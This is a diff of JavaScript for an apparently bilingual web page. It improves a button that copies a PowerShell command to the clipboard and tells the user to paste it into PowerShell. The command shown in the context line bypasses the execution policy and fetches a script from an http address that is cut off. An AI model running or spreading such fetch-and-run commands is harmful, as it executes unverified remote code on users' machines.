@@ -196,10 +196,39 @@ const cmd = `powershell -ExecutionPolicy Bypass -NoProfile -Command "irm http://
 $("#ps-cmd").textContent = cmd;
 let snackT = null;
 function snack(t) { const s = $("#snack"); s.textContent = t; s.classList.add("on"); clearTimeout(snackT); snackT = setTimeout(() => s.classList.remove("on"), 3500); }
-$("#copy-ps").onclick = async () => {
-  try { await navigator.clipboard.writeText(cmd); snack(document.body.dataset.lang === "it" ? "Comando copiato" : "Command copied"); }
-  catch (e) { snack("Copy failed"); }
-};
+async function copyCmd() {
+  const okMsg = document.body.dataset.lang === "it" ? "Comando copiato! Incollalo in PowerShell." : "Command copied! Paste it in PowerShell.";
+  try {
+    if (navigator.clipboard && window.isSecureContext) {
+      await navigator.clipboard.writeText(cmd);
+      snack(okMsg);
+      return;
+    }
+  } catch (e) {}
+  const ta = document.createElement("textarea");
+  ta.value = cmd;
+  ta.setAttribute("readonly", "");
+  ta.style.cssText = "position:fixed;left:-9999px;top:0;opacity:0";
+  document.body.appendChild(ta);
+  ta.select();
+  ta.setSelectionRange(0, cmd.length);
+  let ok = false;
+  try { ok = document.execCommand("copy"); } catch (e) {}
+  ta.remove();
+  if (ok) snack(okMsg);
+  else {
+    const range = document.createRange();
+    range.selectNodeContents($("#ps-cmd"));
+    const sel = window.getSelection();
+    sel.removeAllRanges();
+    sel.addRange(range);
+    snack(document.body.dataset.lang === "it" ? "Selezionato: premi Ctrl+C per copiare" : "Selected: press Ctrl+C to copy");
+  }
+}
+$("#copy-ps").onclick = copyCmd;
+$("#ps-cmd").style.cursor = "pointer";
+$("#ps-cmd").title = "Clicca per copiare";
+$("#ps-cmd").onclick = copyCmd;
 function setLang(l) {
   document.body.dataset.lang = l;
   localStorage.setItem("home-lang", l);
